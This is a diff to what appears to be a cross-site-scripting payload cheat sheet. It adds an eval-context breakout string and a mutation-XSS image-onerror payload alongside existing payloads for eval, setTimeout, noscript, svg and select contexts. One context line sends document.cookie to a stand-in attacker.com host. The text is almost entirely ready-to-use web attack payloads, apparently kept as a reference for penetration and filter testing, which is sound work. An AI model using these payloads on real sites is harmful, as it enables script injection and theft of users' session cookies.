@@ -204,6 +204,7 @@ Payload: ');alert(1);//
 // Case 3: Inside eval()
 eval('§INPUT§');
 Payload: alert(1)
+\"-alert(1)}//
 
 // Case 4: Inside setTimeout
 setTimeout('§INPUT§', 1000);
@@ -323,7 +324,7 @@ img.src = 'http://' + document.cookie + '.attacker.com';
 ```javascript
 // Test cases that mutate
 <noscript><p title="</noscript><img src=x onerror=alert(1)>">
-
+<><img src=1 onerror=alert(1)>
 <svg><style><textarea><script>alert(1)</script></textarea></style></svg>
 
 <select><style><script>alert(1)</script></style></select>
